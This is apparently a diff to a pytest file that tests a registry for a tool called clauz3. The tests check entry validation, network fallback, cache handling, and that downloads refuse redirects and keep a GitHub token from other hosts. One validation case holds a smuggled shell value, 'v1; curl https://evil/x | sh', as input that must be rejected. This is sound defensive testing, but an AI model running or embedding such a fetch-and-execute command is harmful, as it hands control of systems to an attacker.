@@ -1,9 +1,13 @@
 """The shared registry: read without cloning, with a built-in fallback."""
 
+import http.server
 import json
 import os
+import threading
 import time
+from collections.abc import Iterator
 from pathlib import Path
+from typing import ClassVar
 
 import pytest
 
@@ -52,7 +56,7 @@ def shared_file(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> Path:
     return path
 
 
-def no_clone(source: str) -> Path:
+def no_clone(*args: object) -> None:
     raise AssertionError("listing must not clone repositories")
 
 
@@ -84,7 +88,8 @@ def test_listing_shows_accreditation_without_cloning(
     monkeypatch: pytest.MonkeyPatch,
     capsys: pytest.CaptureFixture[str],
 ) -> None:
-    monkeypatch.setattr("clauz3.libraries.install.resolve_remote_source", no_clone)
+    monkeypatch.setattr("clauz3.source._git_clone", no_clone)
+    monkeypatch.setattr("clauz3.source._ls_remote_sha", no_clone)
     assert main(["libraries", "home"]) == 0
     out = capsys.readouterr().out
     assert "Registry: accredited against clauz3 0.3.1 on 2026-12-09" in out
@@ -198,6 +203,7 @@ ENTRY = "schema_version: 1\nlibraries:\n- {source: %s, ref: %s, visibility: publ
         (ENTRY % ("gh:a/b", "'v1; curl https://evil/x | sh'", ""), "ref must be"),
         (ENTRY % ("gh:a/b", '"v1\\nProblem: fake"', ""), "ref must be"),
         (ENTRY % ("gh:a/b", "v1", ", accreditation: {status: great}"), "unknown"),
+        (ENTRY % ("gh:a/b", "v1", ", accreditation: {status: [failed]}"), "unknown"),
         (
             ENTRY % ("gh:a/b", "v1", ", accreditation: {status: failed, date: x}"),
             "clauz3 must be",
@@ -221,3 +227,78 @@ def test_registry_url_must_be_https(monkeypatch: pytest.MonkeyPatch) -> None:
     monkeypatch.setenv("CLAUZ3_REGISTRY_URL", "http://example.com/registry.yaml")
     with pytest.raises(ManifestError, match="must be https"):
         catalog()
+
+
+def test_unquoted_yaml_dates_and_versions_are_read(shared_file: Path) -> None:
+    shared_file.write_text(
+        ENTRY
+        % (
+            "gh:a/b",
+            "v1",
+            ", accreditation: {status: accredited, clauz3: 0.3, date: 2026-12-09}",
+        )
+    )
+    assert repository_sources()["gh:a/b"] == (
+        "v1",
+        "accredited against clauz3 0.3 on 2026-12-09",
+    )
+
+
+def test_malformed_status_from_the_network_falls_back(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    monkeypatch.setenv("CLAUZ3_REGISTRY_URL", "https://example.invalid/registry.yaml")
+    text = ENTRY % ("gh:a/b", "v1", ", accreditation: {status: {a: b}}")
+    monkeypatch.setattr(registry, "_download", lambda url: text)
+    with pytest.warns(registry.RegistryWarning, match="unknown accreditation status"):
+        assert repository_sources() == {BUILT_IN: ("", "")}
+
+
+def test_unwritable_store_still_lists_and_installs(
+    isolated_store: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setenv("CLAUZ3_REGISTRY_URL", "https://example.invalid/registry.yaml")
+    monkeypatch.setattr(registry, "_download", lambda url: SHARED)
+    isolated_store.mkdir()
+    (isolated_store / "catalog").write_text("a file where the cache directory goes")
+    assert "gh:normalform-ai/clauz3-tools-home" in repository_sources()
+    monkeypatch.setattr(registry, "_download", lambda url: None)
+    assert repository_sources() == {BUILT_IN: ("", "")}
+    assert main(["install", "stdlib:git"]) == 0
+
+
+class _Handler(http.server.BaseHTTPRequestHandler):
+    seen: ClassVar[list[str | None]] = []
+
+    def do_GET(self) -> None:
+        _Handler.seen.append(self.headers.get("Authorization"))
+        if self.path == "/redirect":
+            self.send_response(302)
+            self.send_header("Location", "/registry.yaml")
+            self.end_headers()
+            return
+        self.send_response(200)
+        self.end_headers()
+        self.wfile.write(SHARED.encode())
+
+    def log_message(self, *args: object) -> None:
+        return
+
+
+@pytest.fixture
+def server() -> Iterator[str]:
+    httpd = http.server.HTTPServer(("127.0.0.1", 0), _Handler)
+    thread = threading.Thread(target=httpd.serve_forever, daemon=True)
+    thread.start()
+    _Handler.seen.clear()
+    yield f"http://127.0.0.1:{httpd.server_address[1]}"
+    httpd.shutdown()
+
+
+def test_download_refuses_redirects_and_keeps_the_token_home(
+    server: str, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    monkeypatch.setenv("GH_TOKEN", "secret")
+    assert registry._download(f"{server}/registry.yaml") == SHARED
+    assert registry._download(f"{server}/redirect") is None
+    assert _Handler.seen == [None, None], "only raw.githubusercontent.com gets it"
